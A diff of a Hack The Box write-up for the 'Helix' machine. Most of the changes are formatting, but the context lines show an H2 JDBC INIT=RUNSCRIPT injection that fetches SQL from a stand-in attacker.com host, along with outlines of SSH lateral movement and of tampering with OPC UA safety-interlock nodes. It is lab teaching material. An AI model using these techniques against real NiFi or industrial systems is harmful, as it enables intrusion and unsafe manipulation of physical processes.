@@ -1,10 +1,16 @@
-# Helix — Hack The Box Writeup
+# 🧬 Helix — Hack The Box Writeup
+
+![Platform](https://img.shields.io/badge/Platform-Hack%20The%20Box-9fef00?style=flat-square&logo=hackthebox&logoColor=0b121f)
+![OS](https://img.shields.io/badge/OS-Ubuntu%2022.04.5%20LTS-0ea5e9?style=flat-square&logo=ubuntu&logoColor=white)
+![Difficulty](https://img.shields.io/badge/Difficulty-Medium-f97316?style=flat-square)
+![Focus](https://img.shields.io/badge/Focus-Apache%20NiFi%20%7C%20H2%20JDBC%20%7C%20OPC%20UA-7c3aed?style=flat-square)
+![Status](https://img.shields.io/badge/Status-Rooted-22c55e?style=flat-square)
 
 > A comprehensive guide to exploiting Apache NiFi's H2 JDBC injection vulnerability, lateral movement via SSH, and industrial control system privilege escalation through OPC UA manipulation.
 
 ---
 
-## Table of Contents
+## 📋 Table of Contents
 
 - [Overview](#overview)
 - [Machine Information](#machine-information)
@@ -52,7 +58,7 @@ The attack chain requires understanding each layer's constraints and working *wi
 
 ## Attack Path Summary
 
-```
+```text
 ┌─────────────────────────────────────────────────────────────┐
 │ Port 80 (Nginx) / flow.helix.htb                            │
 └──────────────────────┬──────────────────────────────────────┘
@@ -184,7 +190,7 @@ curl -s http://flow.helix.htb/nifi-api/flow/current-user | jq
 **The Vulnerability:**
 The `INIT` parameter in H2 JDBC URLs can execute SQL scripts on connection:
 
-```
+```text
 jdbc:h2:mem:DATABASE_NAME;INIT=RUNSCRIPT FROM 'http://attacker.com/payload.sql'
 ```
 
@@ -393,7 +399,7 @@ You'll see `127.0.0.1:4840` — this is the OPC UA service (bound to localhost o
 - Each node can be a variable (readable/writable) or object (container)
 
 **Structure for Helix:**
-```
+```text
 Plant
 ├── Reactor
 │   ├── TemperatureRaw (ns=2;i=3)
@@ -413,7 +419,7 @@ Plant
 ### 4.3 The Safety Interlock Logic
 
 **Process Physics:**
-```
+```text
 Temperature = TemperatureRaw + CalibrationOffset
 ```
 
@@ -715,8 +721,10 @@ Attacking SCADA systems requires deep understanding of the actual *process*, not
 4. Manipulate process state (OPC UA nodes)
 5. Satisfy application logic (maintenance window)
 
-**The lesson:** Understanding *why* each layer exists and working with (not against) the system logic makes complex exploits achievable.
+> [!TIP]
+> **💡 The lesson:** Understanding *why* each layer exists and working with (not against) the system logic makes complex exploits achievable.
 
 ---
 
-**Author Notes:** This machine is an excellent representation of real-world ICS/OT environments where IT security, software security, and process safety must all be considered. Great learning experience!
+> [!NOTE]
+> **📝 Author Notes:** This machine is an excellent representation of real-world ICS/OT environments where IT security, software security, and process safety must all be considered. Great learning experience!
